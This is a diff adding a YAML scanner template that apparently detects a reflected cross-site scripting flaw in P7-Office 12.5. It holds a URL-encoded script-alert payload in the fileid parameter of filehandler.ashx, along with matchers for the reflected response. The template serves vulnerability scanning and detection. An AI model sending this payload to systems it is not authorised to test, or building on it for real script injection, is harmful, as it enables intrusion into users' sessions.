@@ -1,0 +1,28 @@
+id: p7-office-xss
+info:
+  name: "\u04207-Office 12.5 - Cross-Site Scripting"
+  severity: medium
+  tags:
+  - p7office
+  - xss
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/Products/Files/HttpHandlers/filehandler.ashx?action=thumb&fileid=%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - 'Can not convert id:'
+    - <script>alert(document.domain)</script>
+  - type: word
+    part: all
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 500
